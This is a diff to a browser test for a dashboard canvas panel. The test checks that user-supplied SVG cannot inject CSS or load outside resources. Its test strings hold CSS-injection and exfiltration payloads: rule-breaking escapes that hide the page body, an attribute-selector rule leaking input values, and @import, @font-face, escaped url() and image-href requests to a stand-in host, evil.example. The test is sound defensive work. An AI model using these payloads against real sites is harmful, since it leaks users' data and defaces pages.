@@ -5,8 +5,9 @@ test.use({ openFeature: { flags: { 'canvas.svgElement': true } } });
 const DASHBOARD_UID = 'canvas-svg-css-scope';
 const EVIL_HOST = 'evil.example';
 
-// CSS escapes and url() tokens the old hand-written splitter misread, plus requests that would
-// leak page data. The browser's parser decides where each rule ends, so this runs in a real browser.
+// CSS escapes and url() tokens the old hand-written splitter misread, plus every way a diagram could
+// request something from outside. The browser's parser decides where each rule ends and which
+// escapes form a url(), so this runs in a real browser.
 const ATTACK_CSS = [
   'a{color:red\\}} body{display:none}',
   'a\\{}{color:red} body{visibility:hidden}',
@@ -14,11 +15,16 @@ const ATTACK_CSS = [
   `input[value^="a"]{background:url(https://${EVIL_HOST}/leak)}`,
   `@font-face{font-family:Inter;src:url(https://${EVIL_HOST}/font.woff2)}`,
   `@import url(https://${EVIL_HOST}/page.css);`,
+  `.esc{--x:u\\72l(https://${EVIL_HOST}/escaped.png);background-image:var(--x)}`,
 ].join(' ');
 
-const svg = `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 100 50">
+const svg = `<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" viewBox="0 0 100 50">
 <style>${ATTACK_CSS} .ok{fill:rgb(0, 128, 0)}</style>
-<foreignObject width="100" height="20"><div xmlns="http://www.w3.org/1999/xhtml"><style>${ATTACK_CSS}</style>label</div></foreignObject>
+<foreignObject width="100" height="20"><div xmlns="http://www.w3.org/1999/xhtml"><style>${ATTACK_CSS}</style>label<img src="https://${EVIL_HOST}/label.png"/><span class="esc">x</span></div></foreignObject>
+<image href="https://${EVIL_HOST}/href.png" width="10" height="10"/>
+<image xlink:href="https://${EVIL_HOST}/xlink.png" width="10" height="10"/>
+<rect style="fill:url(https://${EVIL_HOST}/fill.svg#p)" width="10" height="10"/>
+<rect style="background-image:url(https://${EVIL_HOST}/bg.png)" width="10" height="10"/>
 <rect class="ok" data-cell-id="box" y="20" width="100" height="30"/>
 </svg>`;
 
